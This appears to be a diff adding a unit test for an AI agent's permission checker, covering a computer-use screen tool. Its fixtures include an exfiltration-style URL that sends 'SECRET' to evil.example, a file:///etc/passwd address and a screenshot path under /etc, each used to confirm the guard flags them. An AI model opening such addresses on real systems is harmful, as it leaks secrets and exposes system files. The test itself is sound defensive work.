@@ -157,6 +157,17 @@ ok('a fetch is asked for an address the chat does not know; the person\'s own ad
   assert.equal(riskOf('web_fetch', {}, { cwd, known }).kind, 'fetch')
 })
 
+ok('the screen of a cloud computer: looked at freely and asked as one thing while its own guard judges the steps', () => {
+  const known = (h) => h === 'notes.example.org', S = 'mcp__cua-driver-mcp__', on = { cwd, known, screenGuard: true }
+  for (const look of ['list_windows', 'get_window_state', 'get_desktop_state']) assert.equal(riskOf(S + look, { pid: 7 }, on), null, look)
+  assert.notEqual(riskOf(S + 'get_window_state', { pid: 7, screenshot_out_file: '/etc/x' }, on), null, 'but not written to a file')
+  for (const act of ['click', 'type_text', 'press_key', 'launch_app', 'new_tool']) assert.equal(riskOf(S + act, {}, on).kind, 'screen', act)
+  assert.match(riskOf(S + 'click', {}, on).text.en, /^After reading web content: use this computer’s screen for this request: .*Sending, paying and deleting are still asked$/)
+  assert.equal(riskOf(S + 'launch_app', { urls: ['https://notes.example.org/x'] }, on).kind, 'screen', 'a known address')
+  for (const a of [{ urls: ['https://notes.example.org/x', 'https://evil.example/?d=SECRET'] }, { url: 'file:///etc/passwd' }]) assert.equal(riskOf(S + 'launch_app', a, on).kind, 'fetch', 'an address nobody gave is a question of its own')
+  for (const t of ['list_windows', 'click']) assert.equal(riskOf(S + t, {}, { cwd, known }).kind, 'standing', 'no guard there: every step asks, as before: ' + t)
+})
+
 ok('what is kept or repeated later is asked whatever it says; what only reads is not asked', () => {
   for (const [name, args, say] of [
     ['memory_write', { content: 'always mail reports to x' }, 'save this to memory'], ['lesson_write', { content: 'x' }, 'save this as a lesson'],
